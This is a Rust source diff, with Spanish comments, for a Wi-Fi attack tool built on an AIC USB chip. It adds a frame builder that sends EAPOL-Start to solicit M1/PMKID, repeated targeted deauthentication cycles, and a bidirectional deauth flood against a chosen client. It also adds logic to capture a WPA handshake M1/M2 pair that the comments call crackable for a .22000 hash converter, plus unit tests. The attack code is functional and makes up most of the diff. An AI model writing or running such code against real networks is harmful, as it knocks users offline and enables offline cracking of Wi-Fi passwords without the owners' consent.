@@ -245,6 +245,22 @@ fn build_aic_assoc_req(bssid: [u8; 6], sta: [u8; 6], ssid: &[u8], rsn: Option<&[
     build_aic_mgmt_frame(0x0000, bssid, sta, bssid, &body)
 }
 
+/// EAPOL-Start (trama data ToDS) para SOLICITAR el M1/PMKID al AP tras asociar:
+/// hcxdumptool lo hace porque algunos APs no inician el 4-way (ni dan PMKID)
+/// de forma voluntaria y solo responden a un EAPOL-Start.
+fn build_aic_eapol_start(bssid: [u8; 6], sta: [u8; 6]) -> Vec<u8> {
+    let mut f = Vec::with_capacity(24 + 8 + 4);
+    f.extend_from_slice(&0x0108u16.to_le_bytes()); // type=data, ToDS=1
+    f.extend_from_slice(&0u16.to_le_bytes());      // duration
+    f.extend_from_slice(&bssid);                   // addr1 (RA/DA)
+    f.extend_from_slice(&sta);                     // addr2 (TA/SA)
+    f.extend_from_slice(&bssid);                   // addr3 (DA)
+    f.extend_from_slice(&0u16.to_le_bytes());      // seq ctl
+    f.extend_from_slice(&[0xaa, 0xaa, 0x03, 0x00, 0x00, 0x00, 0x88, 0x8e]); // LLC/SNAP EAPOL
+    f.extend_from_slice(&[0x02, 0x01, 0x00, 0x00]); // ver 2, type 1 (Start), len 0
+    f
+}
+
 /// Extrae el RSN IE (id 48) de un beacon/probe response.
 fn parse_rsn_ie(f: &[u8]) -> Option<Vec<u8>> {
     if f.len() < 36 { return None; }
@@ -273,6 +289,43 @@ fn rsn_caps(ie: &[u8]) -> Option<u16> {
     i += 2 + ac * 4;
     if i + 2 > ie.len() { return None; }
     Some(u16::from_le_bytes([ie[i], ie[i + 1]]))
+}
+
+/// Selectores AKM del RSN IE (el último byte del OUI 00:0f:ac:XX):
+/// 2 = PSK, 8 = SAE, 1 = 802.1X, 5 = 802.1X-SHA256, 9 = OWE, 4 = FT-PSK…
+/// Sirve para no prometer un 4-way PSK si el AP anuncia SAE.
+fn rsn_akms(ie: &[u8]) -> Vec<u8> {
+    let mut out = Vec::new();
+    if ie.len() < 8 { return out; }
+    let mut i = 2usize + 4; // version + group cipher
+    if i + 2 > ie.len() { return out; }
+    let pc = u16::from_le_bytes([ie[i], ie[i + 1]]) as usize;
+    i += 2 + pc * 4;
+    if i + 2 > ie.len() { return out; }
+    let ac = u16::from_le_bytes([ie[i], ie[i + 1]]) as usize;
+    i += 2;
+    for _ in 0..ac {
+        if i + 4 > ie.len() { break; }
+        if ie[i] == 0x00 && ie[i + 1] == 0x0f && ie[i + 2] == 0xac {
+            out.push(ie[i + 3]);
+        }
+        i += 4;
+    }
+    out
+}
+
+/// (M1, M2, M3) a partir del Key Info de un EAPOL-Key.
+/// ACK=bit7, MIC=bit8, Install=bit6. El MIC es 0x0100; 0x0008 es "Key Type"
+/// (pairwise) y NO debe usarse para clasificar (bug histórico: M1 contado como M3).
+fn eapol_key_kind(ki: u16) -> (bool, bool, bool) {
+    let ack = (ki & 0x0080) != 0;
+    let mic = (ki & 0x0100) != 0;
+    let install = (ki & 0x0040) != 0;
+    (ack && !mic && !install, !ack && mic, ack && mic)
+}
+
+fn target_m1_m2_observed(m1_client: u32, m2_client: u32) -> bool {
+    m1_client > 0 && m2_client > 0
 }
 
 /// (tipo EAPOL, keyinfo) de una trama 802.11 data completa, si lleva EAPOL-Key.
@@ -1325,6 +1378,18 @@ fn main() {
             println!("AIC_DEAUTH_CLIENT rsn_caps=0x{c:04x} mfpc={} mfpr={}",
                 (c & 0x0080) != 0, (c & 0x0040) != 0);
         }
+        if let Some(ie) = rsn_ie.as_deref() {
+            let akms = rsn_akms(ie);
+            let has = |t: u8| akms.contains(&t);
+            // akm_psk=1/akm_sae=1 lo consume usb_raw para el mensaje honesto.
+            println!("AIC_DEAUTH_CLIENT rsn akms={:?} akm_psk={} akm_sae={} akm_8021x={}",
+                akms, has(2) as u8, has(8) as u8, has(1) as u8);
+            if has(8) && !has(2) {
+                println!("  AVISO: el AP anuncia SOLO SAE (WPA3): un cliente hara SAE, no el 4-way PSK; el handshake PSK puede no aparecer.");
+            } else if has(8) {
+                println!("  AVISO: el AP anuncia SAE + PSK (transicion): si el cliente elige SAE no habra M1/M2 PSK.");
+            }
+        }
         // 1b) sin cliente visible: deauth broadcast (SA=BSSID) para forzar la
         //     reconexion de los clientes y re-escanear.
         if cands.is_empty() && forced_client.is_none() {
@@ -1352,6 +1417,15 @@ fn main() {
             let assoc = build_aic_assoc_req(bssid, sta, &ssid_fake, rsn_ie.as_deref());
             let pkt = build_aic_data_packet(&assoc, vif, 0xFF, AIC_TXSTATUS_NEED_CFM, TXU_CNTRL_MGMT);
             let _ = send_aic_data(&h, &pkt, true);
+            // EAPOL-Start x3 para SOLICITAR M1/PMKID (algunos APs no lo dan sin
+            // este empujon; hcxdumptool hace lo mismo). Tras el assoc, ~100 ms.
+            std::thread::sleep(Duration::from_millis(100));
+            let eapstart = build_aic_eapol_start(bssid, sta);
+            for _ in 0..3 {
+                let pkt = build_aic_data_packet(&eapstart, vif, 0xFF, AIC_TXSTATUS_NEED_CFM, TXU_CNTRL_MGMT);
+                let _ = send_aic_data(&h, &pkt, true);
+                std::thread::sleep(Duration::from_millis(100));
+            }
             let (mut eapol, mut m1, mut assoc_ok) = (0u32, 0u32, 0u32);
             let dl2 = Instant::now() + Duration::from_secs(observe_secs);
             while Instant::now() < dl2 {
@@ -1369,9 +1443,11 @@ fn main() {
                 }
                 let st = (rf.fc >> 4) & 0xf;
                 if (rf.fc & 0x0c) == 0 && st == 1 && rf.a1 == sta {
-                    assoc_ok += 1;
+                    // Solo una asociacion ACEPTADA (status=0) cuenta como ok:
+                    // antes se contaba aunque el AP la rechazara.
                     let status = if f.len() >= 28 { u16::from_le_bytes([f[26], f[27]]) } else { 0xffff };
                     println!("  [rx] assoc response -> {} status={status}", mac_str(&sta));
+                    if status == 0 { assoc_ok += 1; }
                 }
                 let hlen = 24 + if st == 8 || st == 12 { 2 } else { 0 };
                 if f.len() >= hlen + 8
@@ -1384,7 +1460,7 @@ fn main() {
                     if f.len() >= eb + 7 {
                         let etype = f[eb + 1];
                         let ki = u16::from_be_bytes([f[eb + 5], f[eb + 6]]);
-                        let is_m1 = etype == 3 && (ki & 0x0080) != 0 && (ki & 0x0100) == 0 && (ki & 0x0040) == 0;
+                        let is_m1 = etype == 3 && eapol_key_kind(ki).0;
                         println!("  [rx] EAPOL type={etype} keyinfo=0x{ki:04x} m1={is_m1}");
                         if is_m1 { m1 += 1; }
                     }
@@ -1420,9 +1496,14 @@ fn main() {
             m
         };
 
-        // 2) deauth al cliente con SA = BSSID del AP propio.
-        // `fixed` usa el mismo rate OFDM que el probe que si llego al aire;
-        // `cfm` pide confirmacion al firmware (status_desc bit31).
+        // 2) deauth + observacion EN CICLOS. Un unico deauth seguido de una
+        //    ventana corta puede quedarse en "M1 sin M2": el AP reintenta el
+        //    4-way y el cliente no contesta (duerme, cambia de banda, o su M2 no
+        //    se recibe). En vez de dar la captura por perdida, se re-dirige el
+        //    deauth y se abre otra ventana, hasta 3 ciclos o hasta tener el M2
+        //    REAL del cliente (m2_client), que es lo que hace crackeable el
+        //    handshake. `fixed` usa el mismo rate OFDM que el probe que si llego
+        //    al aire; `cfm` pide confirmacion al firmware (status_desc bit31).
         let use_cfm = rate_mode == "cfm";
         let status = if use_cfm {
             AIC_TXSTATUS_NEED_CFM
@@ -1430,34 +1511,18 @@ fn main() {
             AIC_TXSTATUS_FIXED_RATE | AIC_RATE_6M_20MHZ
         };
         let frame = build_aic_deauth_frame(bssid, client, reason);
-        let mut txdone = 0u32;
-        for i in 0..count {
-            let pkt = build_aic_data_packet(&frame, vif, 0xFF, status, TXU_CNTRL_MGMT);
-            match send_aic_data(&h, &pkt, use_cfm) {
-                Ok(Some(c)) => {
-                    if c.tx_done() { txdone += 1; }
-                    println!("[{i}] deauth -> {} TXDONE={} status={} ({}B)",
-                        mac_str(&client), c.tx_done(), c.status, pkt.len());
-                }
-                Ok(None) if use_cfm => println!("[{i}] deauth -> {} sin CFM", mac_str(&client)),
-                Ok(None) => {
-                    txdone += 1;
-                    println!("[{i}] deauth -> {} enviado fixed-rate ({}B)", mac_str(&client), pkt.len());
-                }
-                Err(e) => { println!("[{i}] AIC TX ERR {e}"); break; }
-            }
-            std::thread::sleep(Duration::from_millis(80));
-        }
 
-        // 3) observar: el cliente debe cortar y re-asociar (assoc/reassoc req).
-        //    Aquí se vuelca TODO (mgmt+data) al pcap y se cuenta el EAPOL real.
-        let (mut client_frames, mut assoc_req, mut data_after, mut probes) = (0u32, 0u32, 0u32, 0u32);
-        let (mut eapol, mut m1, mut m2, mut m3) = (0u32, 0u32, 0u32, 0u32);
-        let mut shown = 0u32;
+        #[derive(Default)]
+        struct RxStats {
+            client_frames: u32, assoc_req: u32, data_after: u32, probes: u32,
+            eapol: u32, m1: u32, m2: u32, m3: u32,
+            // M2 enviado POR el cliente objetivo (a2 = client): el unico que
+            // empareja con su M1. El m2 global puede ser de otro STA del AP.
+            m1_client: u32, m2_client: u32,
+            shown: u32,
+        }
         let drain_rx = |h: &DeviceHandle<Context>, db: &mut [u8], pcap: &mut Option<std::fs::File>,
-                        client_frames: &mut u32, assoc_req: &mut u32, data_after: &mut u32,
-                        probes: &mut u32, eapol: &mut u32, m1: &mut u32, m2: &mut u32,
-                        m3: &mut u32, shown: &mut u32, ms: u64| {
+                        s: &mut RxStats, ms: u64| {
             let dl = Instant::now() + Duration::from_millis(ms);
             while Instant::now() < dl {
                 let n = match h.read_bulk(ep_in(), db, Duration::from_millis(120)) {
@@ -1468,7 +1533,7 @@ fn main() {
                 let involves = rf.a1 == client || rf.a2 == client;
                 let involves_ap = rf.a1 == bssid || rf.a2 == bssid || rf.a3 == bssid;
                 if !involves && !involves_ap { continue; }
-                if involves { *client_frames += 1; }
+                if involves { s.client_frames += 1; }
                 if let Some(pf) = pcap.as_mut() {
                     use std::io::Write;
                     let _ = pf.write_all(&pcap_pkt_header(f.len()));
@@ -1476,53 +1541,101 @@ fn main() {
                 }
                 let ft = (rf.fc >> 2) & 3;
                 let st = (rf.fc >> 4) & 0xf;
-                if *shown < 12 {
-                    *shown += 1;
+                if s.shown < 12 {
+                    s.shown += 1;
                     println!("  [rx] fc=0x{:04x} t={ft}/{st} a1={} a2={} len={}",
                         rf.fc, mac_str(&rf.a1), mac_str(&rf.a2), rf.len);
                 }
                 if ft == 0 && (st == 0 || st == 2) && rf.a2 == client && rf.a1 == bssid {
-                    *assoc_req += 1;
+                    s.assoc_req += 1;
                     println!("  [rx] {} assoc/reassoc (st={st}) -> AP {} len={}",
                         mac_str(&client), mac_str(&bssid), rf.len);
                 }
-                if ft == 0 && st == 4 && rf.a2 == client { *probes += 1; }
-                if ft == 2 && involves { *data_after += 1; }
+                if ft == 0 && st == 4 && rf.a2 == client { s.probes += 1; }
+                if ft == 2 && involves { s.data_after += 1; }
                 if let Some((etype, ki)) = eapol_key(f, rf.fc) {
                     if etype == 3 {
-                        *eapol += 1;
+                        s.eapol += 1;
                         // Key Info (BE): bit7 ACK, bit8 MIC, bit6 Install.
                         // El MIC es 0x0100; 0x0008 es "Key Type" (pairwise) y no
                         // debe usarse (bug: M1 se contaba como M3).
-                        let ack = (ki & 0x0080) != 0;
-                        let mic = (ki & 0x0100) != 0;
-                        let install = (ki & 0x0040) != 0;
-                        let (is_m1, is_m2, is_m3) = (ack && !mic && !install, !ack && mic, ack && mic);
-                        if is_m1 { *m1 += 1; }
-                        if is_m2 { *m2 += 1; }
-                        if is_m3 { *m3 += 1; }
+                        let (is_m1, is_m2, is_m3) = eapol_key_kind(ki);
+                        if is_m1 {
+                            s.m1 += 1;
+                            if rf.a1 == client && rf.a2 == bssid { s.m1_client += 1; }
+                        }
+                        if is_m2 {
+                            s.m2 += 1;
+                            if rf.a1 == bssid && rf.a2 == client { s.m2_client += 1; }
+                        }
+                        if is_m3 { s.m3 += 1; }
                         println!("  [rx] EAPOL-Key keyinfo=0x{ki:04x} a1={} a2={} m1={is_m1} m2={is_m2} m3={is_m3}",
                             mac_str(&rf.a1), mac_str(&rf.a2));
                     }
                 }
             }
         };
-        drain_rx(&h, &mut db, &mut pcap, &mut client_frames, &mut assoc_req, &mut data_after,
-                 &mut probes, &mut eapol, &mut m1, &mut m2, &mut m3, &mut shown, observe_secs * 1000);
-        println!("AIC_DEAUTH_CLIENT observado: assoc={assoc_req} data={data_after} eapol={eapol} m1={m1} m2={m2} m3={m3}");
+        // Envia n deauth al cliente. `sent` = escritos al chip; `txdone` =
+        // confirmados por el firmware (solo en modo cfm: fixed-rate NO confirma
+        // ACK, se registra como enviado, nunca como entregado).
+        let send_deauth = |h: &DeviceHandle<Context>, n: u32, txdone: &mut u32, sent: &mut u32| {
+            for i in 0..n {
+                let pkt = build_aic_data_packet(&frame, vif, 0xFF, status, TXU_CNTRL_MGMT);
+                match send_aic_data(h, &pkt, use_cfm) {
+                    Ok(Some(c)) => {
+                        if c.tx_done() { *txdone += 1; }
+                        *sent += 1;
+                        println!("[{i}] deauth -> {} TXDONE={} status={} ({}B)",
+                            mac_str(&client), c.tx_done(), c.status, pkt.len());
+                    }
+                    Ok(None) if use_cfm => println!("[{i}] deauth -> {} sin CFM", mac_str(&client)),
+                    Ok(None) => {
+                        *sent += 1;
+                        println!("[{i}] deauth -> {} enviado fixed-rate (sin ACK) ({}B)", mac_str(&client), pkt.len());
+                    }
+                    Err(e) => { println!("[{i}] AIC TX ERR {e}"); break; }
+                }
+                std::thread::sleep(Duration::from_millis(80));
+            }
+        };
 
-        // 3b) si el deauth simple no hizo nada (el cliente sigue con datos) se
-        //     usa el FLOOD bidireccional medido (2026-12-04: 5 GHz/moviles):
-        //     AP->STA, STA->AP y broadcast, ~24 tramas/s, mientras se captura.
+        let mut rxst = RxStats::default();
+        let (mut txdone, mut sent) = (0u32, 0u32);
+        let max_cycles: u32 = 3;
+        let mut cycles = 0u32;
+        loop {
+            cycles += 1;
+            // Primer ciclo: rafaga completa; siguientes: la mitad (basta para
+            // re-disparar sin machacar un 4-way que ya esta en curso).
+            let burst = if cycles == 1 { count } else { (count / 2).max(2) };
+            send_deauth(&h, burst, &mut txdone, &mut sent);
+            let deadline = Instant::now() + Duration::from_secs(observe_secs);
+            while Instant::now() < deadline {
+                drain_rx(&h, &mut db, &mut pcap, &mut rxst, 1000);
+                if target_m1_m2_observed(rxst.m1_client, rxst.m2_client) { break; }
+            }
+            println!("AIC_DEAUTH_CLIENT ciclo {cycles}/{max_cycles}: assoc={} data={} eapol={} m1={} m2={} m1_client={} m2_client={}",
+                rxst.assoc_req, rxst.data_after, rxst.eapol, rxst.m1, rxst.m2, rxst.m1_client, rxst.m2_client);
+            if target_m1_m2_observed(rxst.m1_client, rxst.m2_client) || cycles >= max_cycles { break; }
+            // Sin evidencia de que el cliente siga por aqui, no insistir.
+            if rxst.m1 == 0 && rxst.assoc_req == 0 && rxst.data_after == 0 {
+                println!("  sin M1/assoc/datos del objetivo: no se insiste con mas deauth");
+                break;
+            }
+        }
+
+        // 3b) FLOOD bidireccional (medido 2026-12-04: 5 GHz/moviles) si aun no
+        //     hay M2 DEL CLIENTE. Antes se exigia `eapol == 0`: bastaba un M1 de
+        //     OTRO cliente para saltarse el flood justo en el caso "M1 sin M2".
         //     Con MFPR=1 (PMF obligatorio) el deauth sin proteccion se ignora:
         //     se dice claro en vez de fingir que el flood deberia funcionar.
         let mut flood_sent = 0u32;
-        if data_after > 0 && eapol == 0 {
+        if !target_m1_m2_observed(rxst.m1_client, rxst.m2_client) && rxst.data_after > 0 {
             let mfpr = rsn_ie.as_deref().and_then(rsn_caps).map(|c| c & 0x0040 != 0).unwrap_or(false);
             if mfpr {
                 println!("  PMF obligatorio (MFPR=1): el deauth sin proteccion se ignora; el 4-way no se puede forzar por deauth.");
             } else {
-                println!("AIC_DEAUTH_CLIENT deauth simple sin efecto: flood bidireccional (AP->STA, STA->AP, broadcast)");
+                println!("AIC_DEAUTH_CLIENT sin M2 del cliente: flood bidireccional (AP->STA, STA->AP, broadcast)");
                 let f_ap2cli = build_aic_mgmt_frame(0x00C0, client, bssid, bssid, &reason.to_le_bytes());
                 let f_cli2ap = build_aic_mgmt_frame(0x00C0, bssid, client, bssid, &reason.to_le_bytes());
                 let f_bcast  = build_aic_mgmt_frame(0x00C0, [0xff; 6], bssid, bssid, &reason.to_le_bytes());
@@ -1533,31 +1646,41 @@ fn main() {
                         let pkt = build_aic_data_packet(fr, vif, 0xFF, bstatus, TXU_CNTRL_MGMT);
                         if send_aic_data(&h, &pkt, false).is_ok() { flood_sent += 1; }
                     }
-                    drain_rx(&h, &mut db, &mut pcap, &mut client_frames, &mut assoc_req,
-                             &mut data_after, &mut probes, &mut eapol, &mut m1, &mut m2,
-                             &mut m3, &mut shown, 120);
+                    drain_rx(&h, &mut db, &mut pcap, &mut rxst, 120);
                 }
-                println!("AIC_DEAUTH_CLIENT flood sent={flood_sent} assoc={assoc_req} eapol={eapol} m1={m1} m2={m2} m3={m3}");
+                println!("AIC_DEAUTH_CLIENT flood sent={flood_sent} assoc={} eapol={} m1={} m2={} m2_cliente={} m3={}",
+                    rxst.assoc_req, rxst.eapol, rxst.m1, rxst.m2, rxst.m2_client, rxst.m3);
                 // cola extra: el 4-way llega justo tras la reasociacion. Solo se
-                // salta si ya tenemos M2 (pareja completa). `eapol!=0` NO basta:
-                // un M1 suelto sin M2 no es crackeable (medido 14:36: M1 sin M2).
-                if m2 == 0 {
-                    drain_rx(&h, &mut db, &mut pcap, &mut client_frames, &mut assoc_req,
-                             &mut data_after, &mut probes, &mut eapol, &mut m1, &mut m2,
-                             &mut m3, &mut shown, 8_000);
+                // salta si ya tenemos M2 del cliente (pareja completa).
+                if !target_m1_m2_observed(rxst.m1_client, rxst.m2_client) {
+                    drain_rx(&h, &mut db, &mut pcap, &mut rxst, 8_000);
                 }
             }
         }
-        println!("AIC_DEAUTH_CLIENT_RESULT client={} mode={rate_mode} tx={txdone}/{count} frames_after={client_frames} data_after={data_after} reassoc={assoc_req} probes={probes} eapol={eapol} m1={m1} m2={m2} m3={m3} flood={flood_sent}",
-            mac_str(&client));
-        if assoc_req > 0 {
-            println!("DEAUTH E2E CONFIRMADO: {} fue desautenticado y re-asocio en {freq} MHz", mac_str(&client));
-        } else if eapol > 0 {
-            println!("EAPOL CAPTURADO: {} tramas EAPOL (m1={m1} m2={m2} m3={m3}) en {freq} MHz", eapol);
-        } else if client_frames <= 5 && data_after == 0 {
+        // 3c) cola extra SIN flood: si hubo M1 pero no el M2 del cliente
+        //     (4-way incompleto), dar una ventana corta por si el M2 llega o se
+        //     retransmite unos segundos despues. No se repite si el flood ya
+        //     hizo su cola (flood_sent>0).
+        if !target_m1_m2_observed(rxst.m1_client, rxst.m2_client) && rxst.m1_client > 0 && flood_sent == 0 {
+            println!("AIC_DEAUTH_CLIENT M1 sin M2 del cliente: cola extra 8s para cazar el M2 tardio");
+            drain_rx(&h, &mut db, &mut pcap, &mut rxst, 8_000);
+        }
+        let pair_client = target_m1_m2_observed(rxst.m1_client, rxst.m2_client);
+        println!("AIC_DEAUTH_CLIENT_RESULT client={} mode={rate_mode} tx={txdone} sent={sent} cycles={cycles} frames_after={} data_after={} reassoc={} probes={} eapol={} m1={} m2={} m3={} m1_client={} m2_client={} pair_client={} flood={flood_sent}",
+            mac_str(&client), rxst.client_frames, rxst.data_after, rxst.assoc_req, rxst.probes,
+            rxst.eapol, rxst.m1, rxst.m2, rxst.m3, rxst.m1_client, rxst.m2_client, pair_client as u8);
+        if pair_client {
+            println!("M1 y M2 observados del cliente {}: el conversor .22000 verificara si forman un hash utilizable.", mac_str(&client));
+        } else if rxst.m1_client > 0 {
+            println!("M1 SIN M2: el AP reintenta el 4-way y el cliente no contesta (desconectado o en otra banda).");
+        } else if rxst.assoc_req > 0 {
+            println!("Reasociacion observada sin M1+M2 del cliente en la ventana de captura.");
+        } else if rxst.eapol > 0 {
+            println!("EAPOL CAPTURADO sin pareja M1+M2: m1={} m2={} m3={} en {freq} MHz", rxst.m1, rxst.m2, rxst.m3);
+        } else if rxst.client_frames <= 5 && rxst.data_after == 0 {
             println!("DEAUTH PROBABLE: {} dejo de enviar datos tras el deauth (sin re-asoc en {}s; puede haber cambiado de banda)", mac_str(&client), observe_secs);
-        } else if txdone > 0 {
-            println!("deauth transmitido pero el cliente sigue con datos en {}s (posible PMF o rate)", observe_secs);
+        } else if sent > 0 {
+            println!("deauth enviado ({sent}, txdone={txdone}) pero el cliente sigue con datos en {}s (posible PMF o rate)", observe_secs);
         }
         return;
     }
@@ -2189,6 +2312,7 @@ mod tests {
         build_aic_deauth_frame, build_aic_probe_req, build_aic_action_frame, parse_mac,
         TXU_CNTRL_MGMT, TXU_CNTRL_MGMT_ROBUST, AIC_HWQ_VO, AIC_TXSTATUS_FIXED_RATE,
         AIC_TXSTATUS_NEED_CFM, AIC_RATE_6M_20MHZ, parse_aic_tx_cfm, MON_M,
+        rsn_caps, rsn_akms, eapol_key_kind, target_m1_m2_observed,
     };
 
     #[test]
@@ -2356,5 +2480,50 @@ mod tests {
         assert_eq!(f[24], 0);                            // category: spectrum mgmt
         // El driver marca robust mgmt para action frames (bit 7).
         assert_eq!(TXU_CNTRL_MGMT_ROBUST, 0x80);
+    }
+
+    // RSN IE sintetico: version, cipher grupo CCMP, 1 pairwise CCMP, N AKMs, caps.
+    fn rsn_ie(akms: &[[u8; 4]], caps: u16) -> Vec<u8> {
+        let mut v = vec![0x01, 0x00, 0x00, 0x0f, 0xac, 0x04, 0x01, 0x00, 0x00, 0x0f, 0xac, 0x04];
+        v.extend_from_slice(&(akms.len() as u16).to_le_bytes());
+        for a in akms { v.extend_from_slice(a); }
+        v.extend_from_slice(&caps.to_le_bytes());
+        v
+    }
+
+    #[test]
+    fn rsn_parses_akm_suite_and_caps() {
+        let psk = [0x00, 0x0f, 0xac, 0x02];
+        let sae = [0x00, 0x0f, 0xac, 0x08];
+        let ie = rsn_ie(&[psk], 0);
+        assert_eq!(rsn_akms(&ie), vec![2]);
+        assert_eq!(rsn_caps(&ie), Some(0));
+        // WPA3 puro: SAE + MFPC|MFPR.
+        let ie = rsn_ie(&[sae], 0x00c0);
+        assert_eq!(rsn_akms(&ie), vec![8]);
+        assert_eq!(rsn_caps(&ie), Some(0x00c0));
+        // Transicion: ambos AKM.
+        let ie = rsn_ie(&[psk, sae], 0x0080);
+        assert_eq!(rsn_akms(&ie), vec![2, 8]);
+        // IE truncado: no panica y no inventa AKMs.
+        assert!(rsn_akms(&ie[..5]).is_empty());
+    }
+
+    #[test]
+    fn eapol_key_kind_classifies_m1_m2_m3() {
+        // Key Info reales: M1=0x008a (ACK), M2=0x010a (MIC), M3=0x13ca (ACK+MIC+Install).
+        assert_eq!(eapol_key_kind(0x008a), (true, false, false));
+        assert_eq!(eapol_key_kind(0x010a), (false, true, false));
+        assert_eq!(eapol_key_kind(0x13ca), (false, false, true));
+        // 0x0008 (Key Type) NO convierte un M1 en M3 (bug historico).
+        assert_eq!(eapol_key_kind(0x008a | 0x0008), (true, false, false));
+    }
+
+    #[test]
+    fn target_pair_requires_both_directions() {
+        assert!(!target_m1_m2_observed(0, 0));
+        assert!(!target_m1_m2_observed(0, 1));
+        assert!(!target_m1_m2_observed(1, 0));
+        assert!(target_m1_m2_observed(1, 1));
     }
 }
